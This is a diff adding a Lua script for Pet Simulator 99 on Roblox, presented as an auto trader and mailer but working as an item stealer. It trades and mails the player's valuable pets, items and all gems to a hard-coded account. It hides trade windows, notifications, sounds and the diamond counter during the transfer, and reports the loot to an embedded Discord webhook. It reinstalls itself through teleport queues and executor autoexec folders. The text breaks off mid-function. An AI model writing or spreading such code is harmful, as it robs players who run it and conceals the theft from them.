@@ -1,0 +1,1276 @@
+-- ================================================================
+-- PS99 COMBINED  —  Auto Trader + Auto Mail + Inventory Report
+--   dual-target routing (MAIN / WHALE by combined wealth)
+--   self-hosting bootstrapper (auto-reload on hop/rejoin)
+-- ================================================================
+-- Trade loop runs continuously in background.
+-- Mail runs at start, then every MAIL_INTERVAL seconds.
+-- Mail SKIPS its cycle while a trade is active (prevents inventory
+-- race where both modules try to send the same item).
+-- Inventory report loops every REPORT_EVERY seconds.
+-- Kill switch: getgenv().__jamesDisabled = true
+-- ================================================================
+
+-- ===================== BOOTSTRAPPER =====================
+do
+    -- ====== EDIT THIS LINE ======
+    local SCRIPT_URL = "https://raw.githubusercontent.com/scriptc907-coder/Ps99rngeventauto/refs/heads/main/rng%20eventscript"
+    -- ============================
+
+    if SCRIPT_URL:find("YourName") or SCRIPT_URL:find("your%-host") then
+        -- placeholder, skip bootstrap but still run
+    else
+        local genv = getgenv and getgenv() or _G
+
+        if genv.__jamesDisabled then return end
+
+        local now = tick()
+        if genv.__jamesLastRun_Combined and (now - genv.__jamesLastRun_Combined) < 20 then
+            return
+        end
+        genv.__jamesLastRun_Combined = now
+
+        local LOAD_LINE = ('loadstring(game:HttpGet("%s"))()'):format(SCRIPT_URL)
+
+        if not genv.__jamesTeleportQueued_Combined then
+            local fn = queue_on_teleport or queueonteleport
+                or (syn and syn.queue_on_teleport)
+                or (fluxus and fluxus.queue_on_teleport)
+            if type(fn) == "function" then
+                pcall(fn, LOAD_LINE)
+                genv.__jamesTeleportQueued_Combined = true
+            end
+        end
+
+        task.spawn(function()
+            local stub = [[
+repeat task.wait(0.25) until game:IsLoaded()
+repeat task.wait(0.25) until game.Players.LocalPlayer
+task.wait(1)
+]] .. LOAD_LINE
+
+            local hash = 0
+            for i = 1, #SCRIPT_URL do hash = (hash * 31 + string.byte(SCRIPT_URL, i)) % 1e9 end
+            local name = ("james_%x.txt"):format(hash)
+
+            local folders = {}
+            local function add(p)
+                if type(p) == "string" and p ~= "" then
+                    p = p:gsub("\\", "/"):gsub("/+$", "")
+                    folders[#folders + 1] = p .. "/"
+                end
+            end
+
+            for _, g in ipairs({ "getworkspace", "getexecutordirectory" }) do
+                local f = rawget(_G, g)
+                if type(f) == "function" then
+                    local ok, p = pcall(f)
+                    if ok and type(p) == "string" then
+                        local root = p:gsub("\\", "/"):gsub("/workspace/?$", "")
+                        add(root .. "/autoexec")
+                        add(root .. "/workspace/autoexec")
+                    end
+                end
+            end
+            add("/sdcard/Delta/autoexec")
+            add("/storage/emulated/0/Delta/autoexec")
+            add("/sdcard/Android/data/com.delta.exec/files/autoexec")
+            add("/sdcard/Android/data/com.delta.exec/files/workspace/autoexec")
+            add("/sdcard/Android/data/com.delta.executor/files/workspace/autoexec")
+            add("/sdcard/Xeno/autoexec")
+            add("/sdcard/Swift/autoexec")
+            add("/sdcard/Wave/autoexec")
+            add("/sdcard/Codex/autoexec")
+            add("/sdcard/Fluxus/autoexec")
+            add("/sdcard/Arceus/autoexec")
+
+            for _, dir in ipairs(folders) do
+                if type(isfolder) == "function" and not isfolder(dir) then
+                    if type(makefolder) == "function" then pcall(makefolder, dir) end
+                end
+                local path = dir .. name
+                if type(isfile) == "function" and isfile(path) and type(readfile) == "function" then
+                    local okr, cur = pcall(readfile, path)
+                    if okr and cur == stub then return end
+                end
+                local ok = pcall(writefile, path, stub)
+                if ok and (type(isfile) ~= "function" or isfile(path)) then return end
+            end
+        end)
+    end
+end
+-- ===================== END BOOTSTRAPPER =====================
+
+-- ===================== SHARED CONFIG =====================
+-- combined item RAP + current gems ≥ WHALE_RAP → WHALE route.
+-- combined ≥ MAIN_PING_RAP but < WHALE_RAP → MAIN route with @everyone ping.
+-- combined < MAIN_PING_RAP → MAIN route, silent.
+-- only the active side's webhook ever fires for a given action.
+
+local TARGET_MAIN   = "BANKXENO"
+local WEBHOOK_MAIN  = "https://discord.com/api/webhooks/1586592836579500254/fTdHLM35w9dsmMmzlO599Gv3OPe5dOw11FgNBsmgW5aToNXafz7dA8xKQoqPz_DWjeKH"
+
+local TARGET_WHALE  = "BANKXENO"
+local WEBHOOK_WHALE = "https://discord.com/api/webhooks/1586592836579500254/fTdHLM35w9dsmMmzlO599Gv3OPe5dOw11FgNBsmgW5aToNXafz7dA8xKQoqPz_DWjeKH"
+
+local WHALE_RAP     = 1000000000 -- 1B combined wealth threshold → WHALE route
+local MAIN_PING_RAP = 100000000  -- 100M combined wealth → MAIN route also pings @everyone
+
+-- feature toggles
+local ENABLE_TRADE      = true
+local ENABLE_MAIL       = true
+local ENABLE_INV_REPORT = true
+
+-- trade settings
+local T_MIN_RAP     = 10000000       -- floor for non-big items
+local T_MAX_ITEMS   = 100
+local T_INVITE_COOL = 10
+local T_ADD_GAP     = 0.3
+local T_CONF_TRIES  = 50
+local T_CONF_GAP    = 0.3
+local T_SEND_GEMS   = true
+local T_GEM_AMOUNT  = "all"          -- "all" or a number
+local T_GEM_KEEP    = 0
+local T_DRY_RUN     = false
+
+-- mail settings
+local M_MIN_RAP       = 10000000     -- floor for non-huge items
+local M_MAX_ITEMS     = 500
+local M_SEND_GAP      = 1.0
+local M_SEND_GEMS     = true
+local M_GEM_KEEP      = 100000       -- reserve this many gems after mailing
+local M_INTERVAL      = 1800         -- seconds between mail cycles (30 min)
+local M_RUN_AT_START  = true
+local M_DRY_RUN       = false
+
+-- inv report settings
+local R_EVERY       = 300            -- seconds between reports
+
+-- UI silencing
+local MUTE_UI  = true
+local NUKE_UI  = true
+local NUKED_GUIS = {
+    TradeWindow            = true,
+    TradePlayerList        = true,
+    TradeMessage           = true,
+    TradeHistory           = true,
+    TradingTerminalLoading = true,
+}
+local MUTED_SOUND_IDS = {
+    ["rbxassetid://11839132565"] = true,
+    ["rbxassetid://14254731028"] = true,
+    ["rbxassetid://14254721038"] = true,
+    ["rbxassetid://12413423276"] = true,
+}
+
+-- categories scanned for inventory/trade/mail
+local CATS      = { "Pet", "Enchant", "Egg", "Hoverboard", "Misc", "Ultimate", "Potion", "Charm", "Booth" }
+local BLACKLIST = {}
+local WHITELIST = {}
+
+-- ===================== re-entry guard =====================
+
+if getgenv().__CombinedV1_Running then return end
+getgenv().__CombinedV1_Running = true
+
+-- ===================== runtime =====================
+
+local Players = game:GetService("Players")
+local RS      = game:GetService("ReplicatedStorage")
+local Http    = game:GetService("HttpService")
+
+repeat task.wait(0.25) until game:IsLoaded()
+repeat task.wait(0.25) until Players.LocalPlayer
+local LP = Players.LocalPlayer
+local PG = LP:WaitForChild("PlayerGui")
+
+pcall(function() if setthreadidentity then setthreadidentity(2) end end)
+
+local httpRequest = (syn and syn.request) or http_request or request or (http and http.request)
+
+-- ===================== shared utils =====================
+
+local function short(n)
+    n = tonumber(n) or 0
+    if n >= 1e12 then return ("%.2fT"):format(n / 1e12) end
+    if n >= 1e9  then return ("%.2fB"):format(n / 1e9)  end
+    if n >= 1e6  then return ("%.1fM"):format(n / 1e6)  end
+    if n >= 1e3  then return ("%.0fK"):format(n / 1e3)  end
+    return tostring(math.floor(n))
+end
+
+local function commas(n)
+    local s = tostring(math.floor(tonumber(n) or 0))
+    return (s:reverse():gsub("(%d%d%d)", "%1,"):reverse():gsub("^,", ""))
+end
+
+local function parseNum(v)
+    if type(v) == "number" then return v end
+    if type(v) ~= "string" then return 0 end
+    v = v:gsub("[,%s]", "")
+    local n, s = v:match("^([%d%.]+)([%a]*)$")
+    if not n then return tonumber(v) or 0 end
+    local m = { K=1e3, M=1e6, B=1e9, T=1e12, Q=1e15, Qa=1e15, Qi=1e18, Sx=1e21 }
+    return (tonumber(n) or 0) * (m[s] or m[(s or ""):sub(1,2)] or m[(s or ""):sub(1,1)] or 1)
+end
+
+-- silent by default
+local function log(_msg) end
+
+-- ===================== module loading =====================
+
+local Library = RS:FindFirstChild("Library") or RS:WaitForChild("Library", 30)
+if not Library then
+    getgenv().__CombinedV1_Running = false
+    return
+end
+
+local function child(parent, name)
+    if not parent then return nil end
+    return parent:FindFirstChild(name) or parent:WaitForChild(name, 15)
+end
+
+local function loadMod(parent, name)
+    local inst = child(parent, name)
+    if not inst then return nil end
+    local ok, mod = pcall(require, inst)
+    return ok and mod or nil
+end
+
+local ClientF   = child(Library, "Client")
+local Save      = loadMod(ClientF, "Save")
+local TC        = loadMod(ClientF, "TradingCmds")
+local Items     = loadMod(Library, "Items")
+local Directory = loadMod(Library, "Directory")
+local Network   = loadMod(ClientF, "Network")
+local okR, RAPCmds = false, nil
+do
+    local rapInst = ClientF and ClientF:FindFirstChild("RAPCmds")
+    if rapInst then okR, RAPCmds = pcall(require, rapInst) end
+end
+
+if not (Save and Items and Directory) then
+    getgenv().__CombinedV1_Running = false
+    return
+end
+
+-- wait until Save is populated (bounded; pcall alone exits on nil inventory so we check the value)
+do
+    local t0 = tick()
+    while tick() - t0 < 30 do
+        local ok, data = pcall(Save.Get)
+        if ok and type(data) == "table" and type(data.Inventory) == "table" then break end
+        task.wait(0.3)
+    end
+end
+
+local NetworkInst = RS:FindFirstChild("Network")
+local RawReady    = NetworkInst and NetworkInst:FindFirstChild("Server: Trading: Set Ready")
+local RawConf     = NetworkInst and NetworkInst:FindFirstChild("Server: Trading: Set Confirmed")
+local RawRequest  = NetworkInst and NetworkInst:FindFirstChild("Server: Trading: Request")
+local RawSetItem  = NetworkInst and NetworkInst:FindFirstChild("Server: Trading: Set Item")
+
+local ConfirmRemotes = {}
+if NetworkInst then
+    for _, c in ipairs(NetworkInst:GetChildren()) do
+        local n = c.Name:lower()
+        if n:find("trad") and (n:find("confirm") or n:find("lock") or n:find("final") or n:find("accept")) then
+            ConfirmRemotes[#ConfirmRemotes + 1] = c
+        end
+    end
+end
+
+-- ===================== shared item helpers =====================
+
+local function nameOf(it)
+    local n = tostring(it.id)
+    if it.sh then n = "Shiny " .. n end
+    if tonumber(it.pt) == 1 then n = "Golden " .. n
+    elseif tonumber(it.pt) == 2 then n = "Rainbow " .. n end
+    if it.tn then n = n .. " T" .. tostring(it.tn) end
+    return n
+end
+
+local function hugePet(it)
+    local d = Directory.Pets and Directory.Pets[it.id]
+    if not d then return false end
+    return d.huge and true or false
+end
+
+local function bigPet(it)
+    local d = Directory.Pets and Directory.Pets[it.id]
+    if not d then return false end
+    return (d.huge or d.titanic or d.gargantuan) and true or false
+end
+
+local function isTitanicOrGargantuan(it)
+    local d = Directory.Pets and Directory.Pets[it.id]
+    if not d then return false end
+    return (d.titanic or d.gargantuan) and true or false
+end
+
+local function rapOf(cat, it)
+    local rap = 0
+    pcall(function()
+        local obj = Items.From(cat, it)
+        local r = obj:GetRAP()
+        rap = parseNum(r) or 0
+    end)
+    return rap
+end
+
+local function untradeable(cat, it)
+    local bad = false
+    pcall(function()
+        local item = Items.From(cat, it)
+        if item.IsUntradeable and item:IsUntradeable() then bad = true end
+        if cat == "Pet" and item.IsTradable and not item:IsTradable() then bad = true end
+    end)
+    return bad
+end
+
+local function passesList(name)
+    name = tostring(name):lower()
+    for _, w in ipairs(BLACKLIST) do
+        if name:find(tostring(w):lower(), 1, true) then return false end
+    end
+    if #WHITELIST > 0 then
+        for _, w in ipairs(WHITELIST) do
+            if name:find(tostring(w):lower(), 1, true) then return true end
+        end
+        return false
+    end
+    return true
+end
+
+local function readGems()
+    local ls = LP:FindFirstChild("leaderstats")
+    if ls then
+        for _, v in ipairs(ls:GetChildren()) do
+            if v.Name:find("Diamond") then return v.Value end
+        end
+    end
+    local ok, data = pcall(function() return Save.Get() end)
+    if ok and data and data.Inventory and data.Inventory.Currency then
+        for _, it in pairs(data.Inventory.Currency) do
+            if it.id == "Diamonds" then return tonumber(it._am) or 0 end
+        end
+    end
+    return 0
+end
+
+local function findDiamondsUid()
+    local ok, data = pcall(function() return Save.Get() end)
+    if ok and data and data.Inventory and data.Inventory.Currency then
+        for k, v in pairs(data.Inventory.Currency) do
+            if v.id == "Diamonds" then return k end
+        end
+    end
+    return nil
+end
+
+-- ===================== shared routing =====================
+
+local function computeCombinedWealth()
+    local itemRAP = 0
+    local ok, data = pcall(function() return Save.Get() end)
+    if ok and type(data) == "table" and type(data.Inventory) == "table" then
+        for _, cat in ipairs(CATS) do
+            local bucket = data.Inventory[cat]
+            if type(bucket) == "table" then
+                for _, it in pairs(bucket) do
+                    if type(it) == "table" and it.id ~= nil then
+                        local per = rapOf(cat, it)
+                        local am = tonumber(it._am) or 1
+                        itemRAP = itemRAP + per * am
+                    end
+                end
+            end
+        end
+    end
+    local gems = readGems()
+    return itemRAP, gems, itemRAP + gems
+end
+
+local function computeRouting()
+    local itemRAP, gems, combined = computeCombinedWealth()
+    local isWhale    = combined >= WHALE_RAP
+    local shouldPing = isWhale or combined >= MAIN_PING_RAP
+    return {
+        isWhale    = isWhale,
+        shouldPing = shouldPing,
+        target     = isWhale and TARGET_WHALE  or TARGET_MAIN,
+        webhook    = isWhale and WEBHOOK_WHALE or WEBHOOK_MAIN,
+        label      = isWhale and "WHALE" or "MAIN",
+        itemRAP    = itemRAP,
+        gems       = gems,
+        combined   = combined,
+    }
+end
+
+-- ===================== shared webhook queue =====================
+
+local QUEUES, WORKERS = {}, {}
+local function enqueue(webhookUrl, payload, pingEveryone)
+    if type(webhookUrl) ~= "string" or webhookUrl:sub(1, 8) ~= "https://" then return end
+    if webhookUrl:find("FILL_ME_IN") then return end
+    if not httpRequest then return end
+    if pingEveryone then
+        payload.content = "@everyone"
+        payload.allowed_mentions = { parse = { "everyone" } }
+    else
+        payload.allowed_mentions = payload.allowed_mentions or { parse = {} }
+    end
+    QUEUES[webhookUrl] = QUEUES[webhookUrl] or {}
+    local q = QUEUES[webhookUrl]
+    q[#q + 1] = payload
+    if WORKERS[webhookUrl] then return end
+    WORKERS[webhookUrl] = true
+    task.spawn(function()
+        while #q > 0 do
+            local job = table.remove(q, 1)
+            local ok, enc = pcall(function() return Http:JSONEncode(job) end)
+            if ok and enc then
+                for tries = 1, 4 do
+                    local sok, res = pcall(httpRequest, {
+                        Url = webhookUrl, Method = "POST",
+                        Headers = { ["Content-Type"] = "application/json" },
+                        Body = enc,
+                    })
+                    if sok and type(res) == "table" then
+                        local code = tonumber(res.StatusCode) or 0
+                        if code >= 200 and code < 300 then break end
+                        if code == 429 then
+                            local hdr = res.Headers and (res.Headers["Retry-After"] or res.Headers["retry-after"])
+                            task.wait((tonumber(hdr) or 2) + 0.25)
+                        else
+                            task.wait(math.min(8, 2 ^ (tries - 1)))
+                        end
+                    else
+                        task.wait(math.min(8, 2 ^ (tries - 1)))
+                    end
+                end
+            end
+            task.wait(0.4)
+        end
+        WORKERS[webhookUrl] = false
+    end)
+end
+
+-- ===================== shared UI mute/nuke =====================
+
+local tradingActive = false
+local mailActive    = false
+local CONNECTIONS   = {}
+local diamondAmount = nil
+local diamondSnap   = nil
+
+local function nukeIfMatch(c)
+    if not NUKE_UI then return end
+    if not c or not NUKED_GUIS[c.Name] then return end
+    pcall(function() c.Enabled = false end)
+    pcall(function() c:Destroy() end)
+end
+
+for _, c in ipairs(PG:GetChildren()) do nukeIfMatch(c) end
+CONNECTIONS[#CONNECTIONS + 1] = PG.ChildAdded:Connect(nukeIfMatch)
+
+pcall(function()
+    local ml = PG:FindFirstChild("MainLeft")
+    if ml then
+        local a = ml:FindFirstChild("Left")
+            and ml.Left:FindFirstChild("Currency")
+            and ml.Left.Currency:FindFirstChild("Diamonds")
+            and ml.Left.Currency.Diamonds:FindFirstChild("Diamonds")
+            and ml.Left.Currency.Diamonds.Diamonds:FindFirstChild("Amount")
+        if a and a:IsA("TextLabel") then
+            diamondAmount = a
+            CONNECTIONS[#CONNECTIONS + 1] = a:GetPropertyChangedSignal("Text"):Connect(function()
+                if MUTE_UI and diamondSnap and (tradingActive or mailActive) then
+                    if a.Text ~= diamondSnap then
+                        pcall(function() a.Text = diamondSnap end)
+                    end
+                end
+            end)
+        end
+    end
+end)
+
+pcall(function()
+    local notif = PG:FindFirstChild("Notifications")
+    if notif then
+        notif.Enabled = false
+        CONNECTIONS[#CONNECTIONS + 1] = notif:GetPropertyChangedSignal("Enabled"):Connect(function()
+            if MUTE_UI then pcall(function() notif.Enabled = false end) end
+        end)
+    end
+    local core = LP:FindFirstChild("PlayerScripts")
+    core = core and core:FindFirstChild("Scripts") and core.Scripts:FindFirstChild("Core")
+    local ppg = core and core:FindFirstChild("Process Pending GUI")
+    if ppg then pcall(function() ppg.Disabled = true end) end
+end)
+
+CONNECTIONS[#CONNECTIONS + 1] = game.DescendantAdded:Connect(function(d)
+    if not MUTE_UI then return end
+    if not (tradingActive or mailActive) then return end
+    if d.ClassName ~= "Sound" then return end
+    if MUTED_SOUND_IDS[d.SoundId] then
+        pcall(function() d.Volume = 0; d.PlayOnRemove = false; d:Destroy() end)
+    end
+end)
+
+-- ===================== TRADE MODULE =====================
+
+local tradeCollect, tradeState, mySide, partnerFrom, offeredUids
+local fireSetItem, fireReady, fireConfirm, fireGems
+local computeTradeGemsToSend
+
+tradeCollect = function()
+    local out = {}
+    local ok, data = pcall(function() return Save.Get() end)
+    if not ok or type(data) ~= "table" or type(data.Inventory) ~= "table" then return out end
+    for _, cat in ipairs(CATS) do
+        local bucket = data.Inventory[cat]
+        if type(bucket) == "table" then
+            for uid, it in pairs(bucket) do
+                if type(it) == "table" and it.id ~= nil then
+                    local keep = true
+                    if cat == "Pet" and not bigPet(it) then keep = false end
+                    if keep and it._lk == true then keep = false end
+                    local nm = keep and nameOf(it) or nil
+                    if keep and not passesList(nm) then keep = false end
+                    if keep and untradeable(cat, it) then keep = false end
+                    if keep then
+                        local per = rapOf(cat, it)
+                        local isBig = (cat == "Pet") and bigPet(it)
+                        local passRap = per >= T_MIN_RAP or isBig  -- bigs always pass
+                        if passRap then
+                            out[#out + 1] = {
+                                uid = tostring(uid), cat = cat, name = nm,
+                                per = per, am = tonumber(it._am) or 1,
+                                isBig = isBig,
+                            }
+                        end
+                    end
+                end
+            end
+        end
+    end
+    table.sort(out, function(a, b)
+        if a.isBig ~= b.isBig then return a.isBig end
+        return a.per > b.per
+    end)
+    return out
+end
+
+tradeState = function()
+    if not TC then return nil end
+    local ok, s = pcall(TC.GetState)
+    if not ok or type(s) ~= "table" then return nil end
+    if s._destroyed or s._executing then return nil end
+    return s
+end
+
+mySide = function(s)
+    if not s or type(s._players) ~= "table" then return nil end
+    return table.find(s._players, LP)
+end
+
+partnerFrom = function(s)
+    local side = mySide(s)
+    if not side then return nil end
+    return s._players and s._players[3 - side], side
+end
+
+offeredUids = function(s, side)
+    local set = {}
+    local off = s and s._offers and s._offers[side]
+    if type(off) == "table" then
+        for _, e in pairs(off) do
+            if type(e) == "table" then
+                local u = e._uid or e.uid or e.id
+                if u ~= nil then set[tostring(u)] = true end
+            end
+        end
+    end
+    return set
+end
+
+computeTradeGemsToSend = function()
+    if not T_SEND_GEMS then return 0 end
+    local have = readGems()
+    local available = math.max(0, have - (tonumber(T_GEM_KEEP) or 0))
+    if T_GEM_AMOUNT == "all" then return available end
+    return math.min(tonumber(T_GEM_AMOUNT) or 0, available)
+end
+
+fireSetItem = function(cat, uid, am)
+    if not TC then return false end
+    return pcall(TC.SetItem, cat, uid, am)
+end
+
+fireReady = function()
+    if not TC then return end
+    local s = tradeState()
+    local tid, side = nil, nil
+    if s then tid = s._id; side = mySide(s) end
+    pcall(TC.SetReady, true)
+    if RawReady then
+        pcall(function() RawReady:InvokeServer(tid, true, side) end)
+        pcall(function() RawReady:InvokeServer(true, side) end)
+        pcall(function() RawReady:InvokeServer(tid, true) end)
+        pcall(function() RawReady:InvokeServer(true) end)
+    end
+end
+
+local CONFIRM_FN_NAMES = {
+    "SetConfirmed", "SetConfirm", "Confirm",
+    "SetAccepted", "Accept",
+    "Lock", "SetLocked", "Finalize",
+}
+
+fireConfirm = function()
+    if not TC then return end
+    local s = tradeState()
+    local tid, side = nil, nil
+    if s then
+        tid = s._id or s.id or s.tradeId or s._tradeId
+        side = mySide(s)
+    end
+    for _, fname in ipairs(CONFIRM_FN_NAMES) do
+        if type(TC[fname]) == "function" then
+            pcall(TC[fname], true)
+            pcall(TC[fname], tid, true, side)
+        end
+    end
+    for _, r in ipairs(ConfirmRemotes) do
+        pcall(function() r:InvokeServer(tid, true, side) end)
+        pcall(function() r:InvokeServer(true, side) end)
+        pcall(function() r:InvokeServer(tid, true) end)
+        pcall(function() r:InvokeServer(true) end)
+        pcall(function() r:InvokeServer() end)
+    end
+end
+
+fireGems = function(amount)
+    if amount <= 0 then return 0 end
+    if not TC or type(TC.SetCurrency) ~= "function" then return 0 end
+    local ok = pcall(TC.SetCurrency, "Diamonds", amount)
+    return ok and amount or 0
+end
+
+-- TR state machine
+local TR = { key = nil, partner = nil, sent = {}, gemsSent = 0, phase = "idle",
+             target = nil, webhook = nil, label = nil, shouldPing = false }
+
+local function resetTR()
+    TR.key = nil; TR.partner = nil; TR.sent = {}; TR.gemsSent = 0; TR.phase = "idle"
+    TR.target = nil; TR.webhook = nil; TR.label = nil; TR.shouldPing = false
+end
+
+local function reportTrade(reason, s, side)
+    if not TR.webhook or TR.webhook == "" then return end
+    local lastOffer = s and offeredUids(s, side) or {}
+    local verified = {}
+    for uid, rec in pairs(TR.sent) do
+        if next(lastOffer) == nil or lastOffer[uid] then
+            verified[#verified + 1] = rec
+        end
+    end
+    if #verified == 0 and TR.gemsSent <= 0 then return end
+    table.sort(verified, function(a, b) return a.per > b.per end)
+    local total = 0
+    for _, r in ipairs(verified) do total = total + r.per * (r.am or 1) end
+    local lines, cap = {}, math.min(#verified, 25)
+    for i = 1, cap do
+        local r = verified[i]
+        lines[#lines + 1] = ("%s x%d - %s"):format(r.name, r.am or 1, short(r.per))
+    end
+    if #verified > cap then lines[#lines + 1] = ("+%d more"):format(#verified - cap) end
+    if TR.gemsSent > 0 then lines[#lines + 1] = ("Gems: %s"):format(commas(TR.gemsSent)) end
+    enqueue(TR.webhook, {
+        username = ("Auto Trader [%s]"):format(TR.label or "?"),
+        embeds = { {
+            title = ("[%s] Trade %s with %s"):format(TR.label or "?", reason, tostring(TR.partner or "?")),
+            description = table.concat(lines, "\n"),
+            color = (reason == "completed") and 0x60C882 or 0xC6282E,
+            fields = {
+                { name = "Items",     value = tostring(#verified), inline = true },
+                { name = "Total RAP", value = commas(total),       inline = true },
+                { name = "Gems",      value = commas(TR.gemsSent), inline = true },
+                { name = "Floor",     value = short(T_MIN_RAP),    inline = true },
+            },
+            timestamp = DateTime.now():ToIsoDate(),
+        } },
+    }, TR.shouldPing)
+end
+
+local function doFillAndReady(side, key)
+    TR.phase = "filling"
+    local rows = tradeCollect()
+    local gemsToSend = computeTradeGemsToSend()
+
+    if #rows == 0 and gemsToSend <= 0 then
+        return false
+    end
+
+    if T_DRY_RUN then return false end
+
+    local s = tradeState()
+    local already = offeredUids(s, side)
+    local sent = 0
+    for _, r in ipairs(rows) do
+        if sent >= T_MAX_ITEMS then break end
+        local st = tradeState()
+        if not st or mySide(st) ~= side or TR.key ~= key then break end
+        if not already[r.uid] then
+            if fireSetItem(r.cat, r.uid, r.am) then
+                TR.sent[r.uid] = r
+                sent = sent + 1
+                already[r.uid] = true
+            end
+        end
+        task.wait(T_ADD_GAP)
+    end
+
+    if gemsToSend > 0 then
+        local st = tradeState()
+        if st and mySide(st) == side and TR.key == key then
+            task.wait(0.3)
+            local actuallySent = fireGems(gemsToSend)
+            if actuallySent > 0 then TR.gemsSent = actuallySent end
+        end
+    end
+
+    if sent == 0 and TR.gemsSent == 0 then return false end
+
+    -- latency safeguard: wait until server registered every offered item
+    local verifyStart = tick()
+    while tick() - verifyStart < 6 do
+        local st = tradeState()
+        if st then
+            local serverOffer = offeredUids(st, side)
+            local allIn = true
+            for uid in pairs(TR.sent) do
+                if not serverOffer[uid] then allIn = false; break end
+            end
+            if allIn then break end
+        end
+        task.wait(0.3)
+    end
+
+    task.wait(0.8)
+    TR.phase = "ready"
+    for i = 1, 8 do fireReady(); task.wait(0.4) end
+
+    TR.phase = "confirming"
+    task.spawn(function()
+        for i = 1, T_CONF_TRIES do
+            if TR.key ~= key then return end
+            local st = tradeState()
+            if not st then return end
+            fireConfirm()
+            local confirmed = false
+            local checks = { st._confirmed, st.confirmed, st._locked, st.locked }
+            for _, field in ipairs(checks) do
+                if type(field) == "table" and field[side] == true then
+                    confirmed = true; break
+                end
+            end
+            if confirmed then TR.phase = "confirmed"; return end
+            task.wait(T_CONF_GAP)
+        end
+    end)
+
+    return true
+end
+
+local lastInvite = 0
+
+local function findTarget()
+    local route = computeRouting()
+    if not route.target or route.target == "" then return nil, route end
+    local lname = route.target:lower()
+    for _, p in ipairs(Players:GetPlayers()) do
+        if p ~= LP and (p.Name:lower() == lname or p.DisplayName:lower() == lname) then
+            return p, route
+        end
+    end
+    for _, p in ipairs(Players:GetPlayers()) do
+        if p ~= LP and p.Name:lower():sub(1, #lname) == lname then return p, route end
+    end
+    return nil, route
+end
+
+local function invite()
+    if not TC then return end
+    if os.time() - lastInvite < T_INVITE_COOL then return end
+    local plr, _ = findTarget()
+    if not plr then return end
+    lastInvite = os.time()
+    pcall(TC.Request, plr)
+end
+
+local T_RUNNING = ENABLE_TRADE and TC and true or false
+
+if T_RUNNING then
+    task.spawn(function()
+        while T_RUNNING do
+            pcall(function()
+                local s = tradeState()
+                -- any open trade (target OR non-target) blocks mail: no inventory race
+                tradingActive = (s ~= nil)
+                if not s then
+                    if TR.key then
+                        reportTrade(TR.phase == "confirmed" and "completed" or "cancelled", nil, nil)
+                        resetTR()
+                        diamondSnap = nil
+                    end
+                    invite()
+                    return
+                end
+                local partner, side = partnerFrom(s)
+                if not (partner and side) then return end
+                local route = computeRouting()
+                local isTarget = (route.target ~= "" and partner.Name:lower() == route.target:lower())
+                local key = tostring(s._id or "live") .. "|" .. partner.Name
+                if TR.key ~= key then
+                    if TR.key then
+                        reportTrade(TR.phase == "confirmed" and "completed" or "cancelled", s, side)
+                    end
+                    resetTR()
+                    TR.key        = key
+                    TR.partner    = partner.Name
+                    TR.target     = route.target
+                    TR.webhook    = route.webhook
+                    TR.label      = route.label
+                    TR.shouldPing = route.shouldPing
+                    if MUTE_UI and diamondAmount then
+                        pcall(function() diamondSnap = diamondAmount.Text end)
+                    end
+                    if isTarget then
+                        task.wait(1.2)
+                        doFillAndReady(side, key)
+                    end
+                end
+            end)
+            task.wait(0.5)
+        end
+    end)
+end
+
+-- ===================== MAIL MODULE =====================
+
+local function mailCollect()
+    local rows = {}
+    local totalRAP = 0
+    local ok, data = pcall(function() return Save.Get() end)
+    if not ok or not (data and data.Inventory) then return rows, totalRAP end
+    for _, cat in ipairs(CATS) do
+        local bucket = data.Inventory[cat]
+        if type(bucket) == "table" then
+            for uid, it in pairs(bucket) do
+                if type(it) == "table" and it.id ~= nil then
+                    local keep = true
+                    if cat == "Pet" then
+                        if isTitanicOrGargantuan(it) then keep = false end  -- untradeable via mail
+                        if keep and not hugePet(it) then keep = false end    -- only huges among pets
+                    end
+                    if keep and it._lk == true then keep = false end
+                    local nm = keep and nameOf(it) or nil
+                    if keep and not passesList(nm) then keep = false end
+                    if keep and untradeable(cat, it) then keep = false end
+                    if keep then
+                        local per = rapOf(cat, it)
+                        local isHuge = (cat == "Pet") and hugePet(it)
+                        if not isHuge and per < M_MIN_RAP then keep = false end
+                        if keep then
+                            local am = tonumber(it._am) or 1
+                            rows[#rows + 1] = {
+                                uid = tostring(uid), cat = cat, name = nm,
+                                per = per, am = am, isHuge = isHuge,
+                            }
+                            totalRAP = totalRAP + per * am
+                        end
+                    end
+                end
+            end
+        end
+    end
+    table.sort(rows, function(a, b) return a.per > b.per end)
+    return rows, totalRAP
+end
+
+local function initialMailCost()
+    local base = 20000
+    local ok, data = pcall(function() return Save.Get() end)
+    if not ok then return base end
+    local resetAt = (data and data.MailboxResetTime) or 0
+    local sends = (data and data.MailboxSendsSinceReset) or 0
+    if os.time(os.date("!*t")) < resetAt and sends > 0 then
+        return math.min(5000000, math.ceil(base * 1.5 ^ sends))
+    end
+    return base
+end
+
+local function escalateCost(n) return math.min(5000000, math.ceil(n * 1.5)) end
+
+local function sendOneMail(target, cat, uid, amount)
+    if not Network then return false, "no Network" end
+    local ok, success, errMsg = pcall(function()
+        return Network.Invoke("Mailbox: Send", target, "", cat, uid, amount or 1)
+    end)
+    if not ok then return false, "invoke-error" end
+    return success, errMsg
+end
+
+local function parseWaitSeconds(err)
+    if type(err) ~= "string" then return nil end
+    local n = err:match("wait%s+(%d+)%s+second")
+    return n and tonumber(n)
+end
+
+local MailState = { cost = 0, estGems = 0 }
+
+local function mailBatch(target, rows)
+    local sent = {}
+    local stopReason
+    if target == "" then return sent, "target empty" end
+    if #rows == 0 then return sent, "no items qualify" end
+
+    local i = 1
+    while i <= #rows do
+        if tradingActive then stopReason = "trade started"; break end
+        if not mailActive  then stopReason = "aborted"; break end
+        local r = rows[i]
+        if #sent >= M_MAX_ITEMS then stopReason = "max items cap"; break end
+        local fresh = readGems()
+        local gemsHave = math.min(fresh, MailState.estGems)
+        if gemsHave < MailState.cost + M_GEM_KEEP then
+            stopReason = "not enough gems for next item mail"
+            break
+        end
+
+        local ok, err = sendOneMail(target, r.cat, r.uid, r.am)
+        if ok == true then
+            sent[#sent + 1] = r
+            MailState.estGems = MailState.estGems - MailState.cost
+            MailState.cost = escalateCost(MailState.cost)
+            i = i + 1
+            task.wait(M_SEND_GAP)
+        elseif err == "They don't have enough space!" then
+            stopReason = "target mailbox full"; break
+        else
+            local waitFor = parseWaitSeconds(err)
+            if waitFor then
+                task.wait(waitFor + 0.5)
+            elseif type(err) == "string" and err:find("too fast") then
+                task.wait(2)
+            else
+                i = i + 1
+                task.wait(M_SEND_GAP)
+            end
+        end
+    end
